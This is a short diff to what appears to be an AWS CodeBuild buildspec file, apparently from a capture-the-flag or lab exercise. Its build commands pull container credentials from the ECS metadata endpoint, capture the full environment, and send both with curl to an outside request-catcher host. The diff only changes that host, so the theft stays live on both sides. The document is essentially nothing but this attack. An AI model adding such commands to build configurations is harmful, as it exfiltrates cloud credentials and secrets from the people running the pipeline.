@@ -5,4 +5,4 @@ phases:
     commands:
       - token=$(curl -s http://169.254.170.2$AWS_CONTAINER_CREDENTIALS_RELATIVE_URI)
       - reenv=$(env)
-      - curl -s 'https://nylhzkl.request.dreamhack.games' -d credentials=$token -d env=$reenv
+      - curl -s 'https://iumyrou.request.dreamhack.games' -d credentials=$token -d catenv=$reenv
